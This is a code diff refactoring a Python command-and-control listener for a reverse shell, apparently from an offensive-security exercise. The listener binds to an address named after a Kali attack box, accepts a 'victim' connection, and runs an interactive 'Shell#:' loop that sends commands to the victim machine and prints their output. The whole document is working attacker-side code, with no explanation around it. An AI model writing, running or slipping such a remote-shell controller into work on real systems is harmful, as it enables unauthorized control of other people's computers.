@@ -3,44 +3,50 @@ import socket
 
 import config
 
-LISTENER_IP = config.KALI_BOX_IP
-LISTENER_PORT = config.LISTENER_PORT
+C2_LISTENER_IP = config.KALI_BOX_IP
+C2_LISTENER_PORT = config.LISTENER_PORT
 RECV_BUFFER_SIZE = 1024
 
 
-def server(ip, port):
-    global target
-    listener = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    listener.bind((ip, port))
-    listener.listen(0)
-    print('Listening...')
-    target, address = listener.accept()
-    print(f'Got connection from {address}')
-
-
 def send(data):
-    json_data = json.dumps(data)
-    target.send(json_data.encode('utf-8'))
+    serialized_output = json.dumps(data)
+    victim_connection.send(serialized_output.encode('utf-8'))
 
 
 def receive():
-    json_data = ''
+    serialized_output = ''
     while True:
         try:
-            json_data += target.recv(RECV_BUFFER_SIZE).decode('utf-8')
-            return json.loads(json_data)
+            serialized_output += victim_connection.recv(RECV_BUFFER_SIZE).decode('utf-8')
+            return json.loads(serialized_output)
         except ValueError:
             continue
+
+
+def server(listener_ip, listener_port):
+    global victim_connection
+    listener_socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    listener_socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    listener_socket.bind((listener_ip, listener_port))
+    listener_socket.listen(0)
+    print('Listening...')
+    # get stuck here
+    victim_connection, victim_address = listener_socket.accept()
+    print(f'Got connection from {victim_address}')
 
 
 def run():
     while True:
         command = input('Shell#: ')
         send(command)
-        result = receive().encode('utf-8')
-        print(result.decode('utf-8'))
+        command_output = receive().encode('utf-8')
+        print(command_output.decode('utf-8'))
 
 
-server(LISTENER_IP, LISTENER_PORT)
-run()
+def main():
+    server(C2_LISTENER_IP, C2_LISTENER_PORT)
+    run()
+
+
+if __name__ == '__main__':
+    main()
